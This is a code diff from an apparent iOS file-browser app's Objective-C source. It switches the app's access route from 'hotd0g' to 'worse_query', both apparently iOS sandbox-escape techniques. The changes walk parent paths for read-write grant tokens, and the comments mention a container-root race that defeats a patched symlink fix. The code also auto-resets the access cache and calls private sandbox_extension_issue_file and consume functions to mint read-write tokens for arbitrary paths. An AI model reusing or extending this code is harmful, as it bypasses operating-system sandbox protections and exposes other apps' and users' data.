-    wq_log(@"grant: access route set to %@", wq_access_route_label(route));
-    if (!changed) return;
-    // What the other route granted or listed must not answer for this one:
-    // folders opened before kept working through the old route's handles, so
-    // a comparison of the two routes was wrong until the app was restarted.
-    // A request running now finishes under the old route: the generation
-    // keeps its grant out of the cache.
-    wq_grants_clear();
-    wq_enumerate_invalidate();
-    wq_hotdog_reset();
-}
-
-// A consumed hotd0g token, kept only when it really opens the requested
-// target (`key`); *outReadWrite reports the token class from wq_hotdog_token_ex,
-// so a read-write token is preferred over a read-only one (hotd0g_wq.py).
-static int64_t wq_hotdog_grant_handle(NSString *key, NSString *candidate, BOOL *outReadWrite)
-{
-    if (outReadWrite) *outReadWrite = NO;
-    BOOL readWrite = NO;
-    int64_t handle = wq_hotdog_token_ex(candidate, &readWrite);
-    if (handle >= 0 && !wq_grant_opens(key)) {
-        wq_release_handle(handle);
-        return -1;
-    }
-    if (handle >= 0 && outReadWrite) *outReadWrite = readWrite;
-    return handle;
-}
-
-// The candidates hotd0g_wq.py's _op_candidate_paths walks: the target, then
-// its parents up to (and including) the first reachable root. A parent token
-// can cover the target with wider (read-write) access, so granting keeps
-// walking until a read-write token is found.
+// The candidate paths for a target: the target, then its parents up to (and
+// including) the first reachable root. A parent token can cover the target
+// with wider (read-write) access, so granting keeps walking until a
+// read-write token is found.
 static NSArray<NSString *> *wq_grant_candidate_paths(NSString *target)
 {
     static NSArray<NSString *> *roots;
@@ -738,47 +1169,133 @@ static NSArray<NSString *> *wq_grant_candidate_paths(NSString *target)
     return out;
 }
 
+// worse_query for one candidate path: the alternative query flags are tried
+// when the first set fails, an access cache repair is done once a minute,
+// and the token is only accepted when it opens the requested target (`key`).
+static int64_t wq_grant_via_worse_query(NSString *key, NSString *candidate, BOOL *outReadWrite)
+{
+    if (outReadWrite) *outReadWrite = NO;
+    static int preferAlt = -1;
+    BOOL raceMode = wq_race_needs_container_swap();
+    BOOL verbose = wq_verbose_grant_path(key) || wq_verbose_grant_path(candidate);
+    BOOL altFirst = preferAlt >= 0 ? (BOOL)preferAlt : !wq_system_areas_reachable();
+    BOOL readWrite = NO;
+    BOOL ranWorseQuery = NO;
+    if (verbose)
+        wq_log(@"grant: request key=%@ candidate=%@ race=%d altFirst=%d", key, candidate, raceMode, altFirst);
+    int64_t handle = wq_query_rw(candidate, altFirst, &readWrite);
+    ranWorseQuery = YES;
+    if (verbose || handle < 0)
+        wq_log(@"grant: candidate %@ -> handle=%lld rw=%d", candidate, (long long)handle, readWrite);
+    // A broken access cache refuses every folder until it is repaired: do
+    // what Settings → Reset Access Cache does (nothing is deleted; anything
+    // in the way is renamed aside), at most once a minute, and ask again.
+    if (handle == -5) {
+        static CFAbsoluteTime lastRepair;
+        if (CFAbsoluteTimeGetCurrent() - lastRepair > 60) {
+            lastRepair = CFAbsoluteTimeGetCurrent();
+            NSString *error = nil;
+            BOOL repaired = wq_reset_access_cache(&error);
+            wq_log(@"grant: access cache repaired automatically%@", repaired ? @"" : [@" — FAILED: " stringByAppendingString:error ?: @"?"]);
+            if (repaired) {
+                readWrite = NO;
+                handle = wq_query_rw(candidate, altFirst, &readWrite);
+                if (verbose || handle < 0)
+                    wq_log(@"grant: candidate %@ after auto-repair -> handle=%lld rw=%d",
+                           candidate, (long long)handle, readWrite);
+            }
+        } else if (verbose) {
+            wq_log(@"grant: access cache repair skipped (already tried within 60s)");
+        }
+    }
+    BOOL usedAlt = altFirst;
+    if (handle >= 0 && !wq_grant_opens(key)) {
+        int openError = errno;
+        wq_log(@"grant: the token for %@ doesn't open it (%@ query flags, %@); releasing and trying the other flags",
+               candidate, altFirst ? @"alternative" : @"standard", wq_errno(openError));
+        wq_release_handle(handle);
+        handle = -8;
+        readWrite = NO;
+    }
+    // The race uses its own fixed flags and already falls back to the legacy
+    // symlink inside wq_query_rw; retrying it with the other legacy flags
+    // would just repeat the same race.
+    if (!raceMode && handle < 0 && handle != -1 && handle != -2) {
+        BOOL altReadWrite = NO;
+        if (verbose)
+            wq_log(@"grant: candidate %@ retrying with %@ query flags", candidate, altFirst ? @"standard" : @"alternative");
+        int64_t alt = wq_query_rw(candidate, !altFirst, &altReadWrite);
+        if (alt >= 0 && !wq_grant_opens(key)) {
+            int openError = errno;
+            wq_log(@"grant: alternate-flags token for %@ doesn't open it (%@)", candidate, wq_errno(openError));
+            wq_release_handle(alt);
+            alt = -8;
+            altReadWrite = NO;
+        }
+        if (alt >= 0) {
+            handle = alt;
+            usedAlt = !altFirst;
+            readWrite = altReadWrite;
+            if (verbose)
+                wq_log(@"grant: candidate %@ alternate query flags -> handle=%lld rw=%d",
+                       candidate, (long long)handle, readWrite);
+        }
+    }
+    // Decided once, by the first grant that works: some targets refuse to
+    // open for their own reasons, and a per-target fallback already covers
+    // the rest, so flipping the preference back and forth only costs queries.
+    if (ranWorseQuery && !raceMode && handle >= 0 && preferAlt < 0) {
+        preferAlt = usedAlt;
+        if (usedAlt != !wq_system_areas_reachable())
+            wq_log(@"grant: the %@ query flags work on this device", usedAlt ? @"alternative" : @"standard");
+    }
+    if (handle >= 0 && outReadWrite) *outReadWrite = readWrite;
+    if (verbose)
+        wq_log(@"grant: candidate %@ final handle=%lld rw=%d", candidate, (long long)handle, readWrite);
+    return handle;
+}
+
 #ifdef WQ_ACCESS_TESTING
-static NSArray<NSString *> *(^wq_test_hotdog_enumerator)(NSString *);
+// Tests override the platform answer so one build can exercise both states.
+// Default "available" keeps every older scan fixture on its original path.
+static int wq_test_worse_query_available_override = 1;
 static BOOL (^wq_test_grant_hook)(NSString *path);
 
-void wq_test_set_hotdog_enumerator(NSArray<NSString *> *(^enumerator)(NSString *))
+void wq_test_set_worse_query_available(BOOL available)
 {
-    wq_test_hotdog_enumerator = [enumerator copy];
+    wq_test_worse_query_available_override = available ? 1 : 0;
 }
 #endif
 
-// This build is hotd0g only: worse_query is gone from every route and from
-// the UI, so these answer NO on every iOS version. hotd0g lists container
-// parents directly instead of relying on worse_query or a full inode scan.
+// Whether worse_query can work here at all. It does not exist before iOS 26
+// and needs an App Group for its token cache. On iOS 27.3+ the legacy symlink
+// is patched, but the container-root race (wq_query_race_rw) restores the
+// technique, so the answer stays YES there.
 BOOL wq_worse_query_available(void)
 {
-    return NO;
+#ifdef WQ_ACCESS_TESTING
+    if (wq_test_worse_query_available_override >= 0)
+        return wq_test_worse_query_available_override == 1;
+#endif
+    if (!wq_worse_query_supported_os()) return NO;
+    return wq_app_group() != nil;
 }
 
 BOOL wq_worse_query_supported_os(void)
 {
-    return NO;
-}
-
-// The direct listing hotd0g enables: once the container parent is granted it
-// is an ordinary readable folder, so no inode scan is needed.
-static NSArray<NSString *> *wq_direct_container_children(NSString *base)
-{
 #ifdef WQ_ACCESS_TESTING
-    if (wq_test_hotdog_enumerator) return wq_test_hotdog_enumerator(base);
+    if (wq_test_worse_query_available_override >= 0)
+        return wq_test_worse_query_available_override == 1;
 #endif
-    // The route preference only applies where worse_query can actually work.
-    // On iOS 17/18 (and patched 27.3+) "worse_query only" would otherwise
-    // leave the app with no access at all.
-    if (wq_worse_query_available() && wq_access_route() == WQAccessRouteWorseQueryOnly) {
-        wq_log(@"enumerate %@: Access Route is 'worse_query only'; not trying hotd0g", base);
-        return nil;
+    if (NSProcessInfo.processInfo.operatingSystemVersion.majorVersion < 26) {
+        static dispatch_once_t once;
+        dispatch_once(&once, ^{
+            NSString *version = NSProcessInfo.processInfo.operatingSystemVersionString ?: @"older iOS";
+            wq_log(@"grant: %@ is below iOS 26, where worse_query does not exist", version);
+        });
+        return NO;
     }
-    if (!wq_hotdog_supports(base)) return nil;
-    NSArray<NSString *> *direct = wq_hotdog_list_dir(base);
-    if (!direct) wq_log(@"enumerate %@: hotd0g could not list it (%@)", base, wq_hotdog_status());
-    return direct;
+    return YES;
 }
 
 // Callers ask for a grant after a denied call and then still branch on that
@@ -811,9 +1328,8 @@ static void wq_grants_make_room(void)
     }
 }
 
-// Whether `key` is granted; a hit becomes the most recently used. Also
-// reports the generation, for a request about to start.
-static BOOL wq_grant_cached(NSString *key, uint64_t *generation)
+// Whether `key` is granted; a hit becomes the most recently used.
+static BOOL wq_grant_cached(NSString *key)
 {
     [gGrantLock lock];
     BOOL known = gGrants[key] != nil;
@@ -821,28 +1337,24 @@ static BOOL wq_grant_cached(NSString *key, uint64_t *generation)
         [gGrantOrder removeObject:key];   // most recently used goes last
         [gGrantOrder addObject:key];
     }
-    if (generation) *generation = gGrantGeneration;
     [gGrantLock unlock];
     return known;
 }
 
-// Stores a new grant, unless the route changed since its request began
-// (then it is released and NO returned). Room is made only now that there
-// is a grant (see wq_grants_make_room).
-static BOOL wq_grant_store(NSString *key, int64_t handle, uint64_t generation)
+// Stores a new grant, releasing it if the same key was stored meanwhile.
+// Room is made only now that there is a grant (see wq_grants_make_room).
+static void wq_grant_store(NSString *key, int64_t handle)
 {
     [gGrantLock lock];
-    BOOL current = generation == gGrantGeneration;
-    BOOL duplicate = current && gGrants[key] != nil;
-    if (current && !duplicate) {
+    BOOL duplicate = gGrants[key] != nil;
+    if (!duplicate) {
         wq_grants_make_room();
         gGrants[key] = @(handle);
         [gGrantRW removeObject:key];
         [gGrantOrder addObject:key];
     }
     [gGrantLock unlock];
-    if (!current || duplicate) wq_release_handle(handle);
-    return current;
+    if (duplicate) wq_release_handle(handle);
 }
 
 // Requests access to `key`: a handle, or a negative code. Called with
@@ -865,10 +1377,8 @@ static int64_t wq_grant_acquire(NSString *key)
     }
     int64_t readFallback = -1;
     for (NSString *candidate in candidates) {
-        // hotd0g is the only access route: no worse_query fallback.
-        if (!wq_hotdog_supports(candidate)) continue;
         BOOL rw = NO;
-        int64_t handle = wq_hotdog_grant_handle(key, candidate, &rw);
+        int64_t handle = wq_grant_via_worse_query(key, candidate, &rw);
         if (handle >= 0) {
             if (rw) {
                 if (readFallback >= 0) wq_release_handle(readFallback);
@@ -883,37 +1393,22 @@ static int64_t wq_grant_acquire(NSString *key)
     return readFallback;
 }
 
-// hotd0g_wq.py's cfg_grant(): prefer a read-write token across the candidate
-// paths, but accept the first usable token even when its class is not named
-// read-write (cfg_push then decides writability with an access check and a
-// real write probe). Keeping the fallback matters because the daemon can
-// return an exception token that is writable without matching the
-// "com.apple.app-sandbox.read-write" marker.
+// Prefers a read-write grant across the candidate paths, but accepts the
+// first usable token as fallback because some tokens are writable without
+// matching the "com.apple.app-sandbox.read-write" marker.
 BOOL wq_grant_read_write(NSString *path)
 {
     wq_grants_init();
     NSString *key = wq_norm(path);
-    // Always ask hotd0g fresh, like cfg_grant() in a new Python process: an
-    // earlier read-only token cached for this folder by the browser must not
-    // stand in for the higher-privilege token cfg_grant() looks for.
-    for (int attempt = 0; attempt < 2; attempt++) {
-        [gGrantAcquireLock lock];
-        uint64_t generation = 0;
-        [gGrantLock lock];
-        generation = gGrantGeneration;
-        [gGrantLock unlock];
-        // Like cfg_grant(): hd_grant() accepts any consumed token (handle > 0)
-        // without opening the path first; cfg_push then checks writability
-        // with a real create/remove probe. wq_grant_acquire's openability
-        // filter is for the normal file browser and must not reject a
-        // ConfigurationProfiles token that DADD grants differently.
-        int64_t fallback = -1;
-        int64_t chosen = -1;
-        for (NSString *candidate in wq_grant_candidate_paths(key)) {
-            if (!wq_hotdog_supports(candidate)) continue;
-            BOOL rw = NO;
-            int64_t handle = wq_hotdog_token_ex(candidate, &rw);
-            if (handle < 0) continue;
+    [gGrantAcquireLock lock];
+    NSArray<NSString *> *candidates = wq_grant_candidate_paths(key);
+    wq_log(@"grant: read-write request key=%@ candidates=%@", key, [candidates componentsJoinedByString:@", "]);
+    int64_t fallback = -1;
+    int64_t chosen = -1;
+    for (NSString *candidate in candidates) {
+        BOOL rw = NO;
+        int64_t handle = wq_grant_via_worse_query(key, candidate, &rw);
+        if (handle >= 0) {
             if (rw) {
                 if (fallback >= 0) wq_release_handle(fallback);
                 chosen = handle;
@@ -922,56 +1417,162 @@ BOOL wq_grant_read_write(NSString *path)
             if (fallback < 0) fallback = handle;
             else wq_release_handle(handle);
         }
-        if (chosen < 0) chosen = fallback;
-        BOOL current = NO, stored = NO;
-        if (chosen >= 0) {
-            [gGrantLock lock];
-            current = generation == gGrantGeneration;
-            if (current) {
-                NSNumber *old = gGrants[key];
-                if (old) {
-                    wq_release_handle(old.longLongValue);
-                    [gGrantOrder removeObject:key];
-                    [gGrantRW removeObject:key];
-                }
-                wq_grants_make_room();
-                gGrants[key] = @(chosen);
-                [gGrantOrder addObject:key];
-                stored = YES;
-            }
-            [gGrantLock unlock];
-            if (!current) wq_release_handle(chosen);
-        }
-        [gGrantAcquireLock unlock];
-        if (chosen < 0) return NO;
-        if (stored) return YES;
     }
-    return NO;
+    if (chosen < 0) chosen = fallback;
+    if (chosen < 0) {
+        int saved = errno;
+        wq_log(@"grant: read-write request FAILED key=%@ candidates=%lu (last error: %@)",
+               key, (unsigned long)candidates.count, wq_errno(saved));
+        [gGrantAcquireLock unlock];
+        errno = saved;
+        return NO;
+    }
+    wq_log(@"grant: read-write request OK key=%@ handle=%lld", key, (long long)chosen);
+    [gGrantLock lock];
+    NSNumber *old = gGrants[key];
+    if (old) {
+        wq_release_handle(old.longLongValue);
+        [gGrantOrder removeObject:key];
+        [gGrantRW removeObject:key];
+    }
+    wq_grants_make_room();
+    gGrants[key] = @(chosen);
+    [gGrantOrder addObject:key];
+    [gGrantLock unlock];
+    [gGrantAcquireLock unlock];
+    return YES;
 }
+
+typedef char *(*wq_issue_file_fn)(const char *, const char *, uint32_t);
+typedef int64_t (*wq_consume_fn)(const char *);
+
+// Keeps the handles behind an issued token (the grant and the consumed copy
+// of the issued token) in a small ring; the oldest pair is released once
+// more than four tokens are held.
+static void wq_keep_issued_handle(int64_t handle)
+{
+    if (handle < 0) return;
+    static NSMutableArray<NSNumber *> *held;
+    static NSLock *lock;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{ held = [NSMutableArray new]; lock = [NSLock new]; });
+    [lock lock];
+    [held addObject:@(handle)];
+    while (held.count > 8) {
+        int64_t old = held.firstObject.longLongValue;
+        [held removeObjectAtIndex:0];
+        wq_release_handle(old);
+    }
+    [lock unlock];
+}
+
+// Grants `path` through worse_query and turns that access into a sandbox
+// extension token for `path` (the blobswap flow): the token is only returned
+// once it actually consumes, and its handles stay alive in a small ring.
+NSString *wq_issue_token(NSString *path, NSString **errorText)
+{
+    if (errorText) *errorText = nil;
+    wq_grants_init();
+    NSString *key = wq_norm(path);
+    [gGrantAcquireLock lock];
+    NSArray<NSString *> *candidates = wq_grant_candidate_paths(key);
+    wq_log(@"token: request token for %@ candidates=%@", key, [candidates componentsJoinedByString:@", "]);
+    int64_t fallback = -1;
+    int64_t grant = -1;
+    for (NSString *candidate in candidates) {
+        BOOL rw = NO;
+        int64_t handle = wq_grant_via_worse_query(key, candidate, &rw);
+        if (handle >= 0) {
+            if (rw) {
+                if (fallback >= 0) wq_release_handle(fallback);
+                grant = handle;
+                break;
+            }
+            if (fallback < 0) fallback = handle;
+            else wq_release_handle(handle);
+        }
+    }
+    if (grant < 0) grant = fallback;
+    if (grant < 0) {
+        int saved = errno;
+        [gGrantAcquireLock unlock];
+        if (errorText) *errorText = [NSString stringWithFormat:@"worse_query did not grant access to %@", path ?: @"(null)"];
+        wq_log(@"token: worse_query did not grant access to %@ (candidates=%lu, last error: %@)",
+               path ?: @"(null)", (unsigned long)candidates.count, wq_errno(saved));
+        errno = saved;
+        return nil;
+    }
+    wq_log(@"token: access granted for %@ handle=%lld", key, (long long)grant);
+
+    static wq_issue_file_fn issue;
+    static wq_consume_fn consume;
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        issue = (wq_issue_file_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_issue_file");
+        if (!issue) {
+            void *lib = dlopen("/usr/lib/libSystem.B.dylib", RTLD_NOW);
+            if (lib) issue = (wq_issue_file_fn)dlsym(lib, "sandbox_extension_issue_file");
+        }
+        consume = (wq_consume_fn)dlsym(RTLD_DEFAULT, "sandbox_extension_consume");
+    });
+    if (!issue || !consume) {
+        wq_release_handle(grant);
+        [gGrantAcquireLock unlock];
+        if (errorText) *errorText = @"sandbox extension functions are unavailable on this device";
+        return nil;
+    }
+
+    errno = 0;
+    char *issued = issue("com.apple.app-sandbox.read-write", key.fileSystemRepresentation, 0);
+    if (!issued) {
+        int err = errno;
+        wq_release_handle(grant);
+        [gGrantAcquireLock unlock];
+        if (errorText) *errorText = [NSString stringWithFormat:@"sandbox_extension_issue_file failed: %s", strerror(err)];
+        wq_log(@"token: issue token for %@ failed: %s", key, strerror(err));
+        return nil;
+    }
+    NSString *token = [NSString stringWithUTF8String:issued];
+    free(issued);
+    if (!token.length) {
+        wq_release_handle(grant);
+        [gGrantAcquireLock unlock];
+        if (errorText) *errorText = @"sandbox_extension_issue_file returned an empty token";
+        return nil;
+    }
+
+    int64_t consumed = consume(token.fileSystemRepresentation);
+    if (consumed < 0) {
+        wq_release_handle(grant);
+        [gGrantAcquireLock unlock];
+        if (errorText) *errorText = [NSString stringWithFormat:@"sandbox_extension_consume failed (%lld)", (long long)consumed];
+        wq_log(@"token: consume issued token for %@ failed: %lld", key, (long long)consumed);
+        return nil;
+    }
+    wq_keep_issued_handle(grant);
+    wq_keep_issued_handle(consumed);
+    [gGrantAcquireLock unlock];
+    wq_log(@"token: issued and consumed token for %@ (%lu bytes)", key, (unsigned long)token.length);
+    return token;
+}
+
 static BOOL wq_grant_unchecked(NSString *path)
 {
     wq_grants_init();
     NSString *key = wq_norm(path);
-    if (wq_grant_cached(key, NULL)) return YES;
-    // A route change while the request ran makes its grant stale: asked
-    // again once, under the new route.
-    for (int attempt = 0; attempt < 2; attempt++) {
-        [gGrantAcquireLock lock];
-        uint64_t generation = 0;
-        // A caller that asked for the same folder may have got it meanwhile.
-        if (wq_grant_cached(key, &generation)) {
-            [gGrantAcquireLock unlock];
-            return YES;
-        }
-        int64_t handle = wq_grant_acquire(key);
-        // Stored before the next request starts, so a caller waiting for
-        // the same folder finds it in the cache.
-        BOOL stored = handle >= 0 && wq_grant_store(key, handle, generation);
+    if (wq_grant_cached(key)) return YES;
+    [gGrantAcquireLock lock];
+    // A caller that asked for the same folder may have got it meanwhile.
+    if (wq_grant_cached(key)) {
         [gGrantAcquireLock unlock];
-        if (handle < 0) return NO;   // failures are retried next time
-        if (stored) return YES;
+        return YES;
     }
-    return NO;
+    int64_t handle = wq_grant_acquire(key);
+    // Stored before the next request starts, so a caller waiting for
+    // the same folder finds it in the cache.
+    if (handle >= 0) wq_grant_store(key, handle);
+    [gGrantAcquireLock unlock];
+    return handle >= 0;   // failures are retried next time
 }
 
 static BOOL wq_is_denied(int err) { return err == EPERM || err == EACCES; }
@@ -4486,32 +5087,16 @@ NSArray<NSString *> *wq_enumerate(NSString *dir, int64_t maxInode, WQScanCancell
     if (cancellation.isCancelled) return nil;
     NSString *base = wq_norm(dir);  // /private/var/... form
     if (maxInode <= 0 && !wq_worse_query_available()) {
-        // iOS 18/17 and patched iOS 27.3+: hotd0g lists the container parents
-        // directly. A full id scan would take hours and then every folder it
-        // found would still refuse to open, so never ask for one here.
-        NSArray<NSString *> *direct = wq_direct_container_children(base);
-        if (!direct) direct = wq_list(base, NULL);
+        // Before iOS 26 worse_query does not exist. A full id scan would
+        // take hours and every folder it found would still refuse to open,
+        // so list this folder directly and never ask for a scan here.
+        NSArray<NSString *> *direct = wq_list(base, NULL);
         if (direct) {
             if (progress) progress(1, 1, direct.count);
             return direct;
         }
-        wq_log(@"enumerate %@: worse_query is unavailable and hotd0g can't list it (%@; route %@); not scanning",
-               dir, wq_hotdog_status(), wq_access_route_label(wq_access_route()));
+        wq_log(@"enumerate %@: worse_query is unavailable; not scanning", dir);
         return nil;
-    }
-    // iOS 26/27 with Prefer hotd0g: when hotd0g works it lists the container
-    // parents directly, the same way as on iOS 18, instead of the app
-    // database or a full id scan (most of an hour the first time). When it
-    // can't (no Siri signature, no carrier), fall through to the usual path.
-    if (maxInode <= 0 && wq_access_route() == WQAccessRoutePreferHotdog && wq_hotdog_supports(base)) {
-        NSArray<NSString *> *direct = wq_direct_container_children(base);
-        if (direct.count) {
-            wq_log(@"enumerate %@: listed %lu items through hotd0g (Prefer hotd0g); no scan needed",
-                   dir, (unsigned long)direct.count);
-            if (progress) progress(1, 1, direct.count);
-            return direct;
-        }
-        wq_log(@"enumerate %@: Prefer hotd0g couldn't list it (%@); using worse_query's listing", dir, wq_hotdog_status());
     }
     struct stat baseStat = {0};
     int baseError = lstat(base.fileSystemRepresentation, &baseStat);
